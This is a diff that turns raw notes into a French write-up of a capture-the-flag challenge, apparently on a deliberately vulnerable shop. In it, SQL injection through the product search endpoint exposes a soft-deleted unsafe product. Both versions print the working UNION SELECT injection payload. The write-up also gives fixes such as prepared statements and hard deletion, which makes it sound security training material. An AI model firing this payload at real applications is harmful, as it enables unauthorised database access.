@@ -1,27 +1,74 @@
-{
-  "id": 11,
-  "name": "Rippertuer Special Juice",
-  "description": {
-    "text": "Contains a magical collection of the rarest fruits gathered from all around the world, 
-    like Cherymoya (Annona cherimola), Jabuticaba (Myrciaria cauliflora), Bael (Aegle marmelos) and others, at an unbelievable price!",
-    "warning": "This item has been made unavailable because of lack of safety standards.",
-    "note": "This product is unsafe! We plan to remove it from the stock!"
-  },
-  "price": 16.99,
-  "deluxePrice": 16.99,
-  "image": "undefined.jpg",
-  "timestamps": {
-    "createdAt": "2025-12-09 09:07:58.088 +00:00",
-    "updatedAt": "2025-12-09 09:07:58.088 +00:00",
-    "deletedAt": "2025-12-09 09:07:58.188 +00:00"
-  }
-}
+# Leaked Unsafe Product
 
-il faut chercher dans la db les produits et ceux supprimé donc celui du dessus 
-RAPPEL : pour avoir tout les produits : 
-GET /rest/products/search?q=banana'))UNION%20SELECT%20*%20FROM%20Products-- HTTP/2
+- **Catégorie** : Sensitive Data Exposure / Injection
+- **Difficulté** : 4
+- **Tags** : SQL Injection, Deleted Items, Product Safety
 
-ensuite petite recherche sur le net et on a ça comme élément dangereux : 
-Hueteroneel, Eurogium Edule
+## Méthodologie
 
-ATTENTION LE CAPTCHA EST PAS EVIDENT...
+1. Utilisation de l'injection SQL
+   - Rappel de la requête pour tous les produits :
+   ```
+   GET /rest/products/search?q=banana'))UNION SELECT * FROM Products--
+   ```
+
+2. Identification du produit dangereux supprimé
+   - Produit ID : 11
+   - Nom : "Rippertuer Special Juice"
+   - Status : `deletedAt` non null (produit supprimé)
+   - Informations extraites :
+   ```json
+   {
+     "id": 11,
+     "name": "Rippertuer Special Juice",
+     "description": {
+       "warning": "This item has been made unavailable because of lack of safety standards.",
+       "note": "This product is unsafe! We plan to remove it from the stock!"
+     },
+     "deletedAt": "2025-12-09 09:07:58.188 +00:00"
+   }
+   ```
+
+3. Recherche des ingrédients dangereux
+   - Recherche internet sur les ingrédients
+   - Ingrédients identifiés comme dangereux :
+     - **Hueteroneel**
+     - **Eurogium Edule**
+
+4. Note : CAPTCHA difficile à résoudre
+
+## Vulnérabilité
+
+- **Type** : Sensitive Data Exposure + SQL Injection
+- **Composant affecté** : Product Database - Deleted Items
+- **Sévérité** : Moyen
+- **Cause** : 
+  - Produits supprimés toujours accessibles via SQL Injection
+  - Informations de sécurité exposées dans la base
+  - Soft delete permet l'accès aux données "supprimées"
+
+## Risques
+
+- Exposition d'informations sur produits dangereux
+- Révélation de problèmes de sécurité produits
+- Potentiel scandale sanitaire si divulgué
+- Atteinte à la réputation
+- Impact métier : Problèmes légaux, amendes sanitaires, perte de confiance
+
+## Actions
+
+- **Correction** : 
+  - Corriger la vulnérabilité SQL Injection (Prepared Statements)
+  - Hard delete pour les produits retirés pour raisons de sécurité
+  - Chiffrer les notes internes dans la base
+  - Séparer les données publiques des notes internes
+  
+- **Prévention** : 
+  - Ne pas stocker d'informations sensibles dans les champs accessibles
+  - Utiliser une table séparée pour les notes internes
+  - Contrôles qualité et sécurité stricts
+  - Documentation et traçabilité des retraits de produits
+
+## Conclusion
+
+- Compétences acquises : Exploitation de SQL Injection pour accéder aux produits supprimés et leurs informations de sécurité, démontrant l'importance du hard delete pour les données sensibles.
